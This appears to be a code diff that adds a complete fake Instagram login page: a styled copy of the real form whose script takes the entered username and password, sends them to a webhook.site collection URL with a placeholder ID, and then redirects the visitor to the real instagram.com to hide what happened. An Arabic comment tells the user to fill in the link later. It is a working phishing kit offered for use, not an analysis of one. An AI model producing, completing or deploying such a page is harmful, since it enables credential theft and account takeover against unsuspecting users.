@@ -1,0 +1,46 @@
+<!DOCTYPE html>
+<html lang="ar" dir="ltr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Instagram</title>
+<style>
+  body{margin:0;font-family:-apple-system,Segoe UI,Roboto,sans-serif;
+       background:#fafafa;display:flex;flex-direction:column;align-items:center}
+  .logo{font-family:'Billabong',cursive;font-size:48px;margin:40px 0 20px;
+        background:linear-gradient(45deg,#f09433,#e6683c,#dc2743,#cc2366,#bc1888);
+        -webkit-background-clip:text;-webkit-text-fill-color:transparent}
+  .box{background:#fff;border:1px solid #dbdbdb;border-radius:8px;
+       padding:30px 20px;width:85%;max-width:350px;text-align:center}
+  input{width:100%;padding:11px;margin:5px 0;border:1px solid #dbdbdb;
+        border-radius:5px;box-sizing:border-box;font-size:14px;background:#fafafa}
+  button{width:100%;padding:9px;margin-top:10px;background:#0095f6;color:#fff;
+         border:none;border-radius:8px;font-weight:bold;font-size:15px}
+  .or{display:flex;align-items:center;gap:10px;margin:18px 0;color:#8e8e8e;font-size:13px}
+  .or::before,.or::after{content:"";flex:1;height:1px;background:#dbdbdb}
+  .fb{color:#385185;font-weight:600;font-size:14px;text-decoration:none}
+  .forgot{color:#00376b;font-size:12px;display:block;margin-top:14px;text-decoration:none}
+</style>
+</head>
+<body>
+  <div class="logo">Instagram</div>
+  <div class="box">
+    <input id="u" type="text" placeholder="Phone number, username, or email">
+    <input id="p" type="password" placeholder="Password">
+    <button onclick="send()">Log In</button>
+    <div class="or">OR</div>
+    <a class="fb" href="#">Log in with Facebook</a>
+    <a class="forgot" href="#">Forgot password?</a>
+  </div>
+<script>
+function send(){
+  const u = document.getElementById('u').value;
+  const p = document.getElementById('p').value;
+  if(!u || !p){ alert('Please fill both fields'); return; }
+  // 👇 استقبال البيانات — عدّل الرابط لاحقًا
+  fetch('https://webhook.site/YOUR-WEBHOOK-ID?u='+encodeURIComponent(u)+'&p='+encodeURIComponent(p));
+  setTimeout(()=> location.href='https://www.instagram.com/', 800);
+}
+</script>
+</body>
+</html>
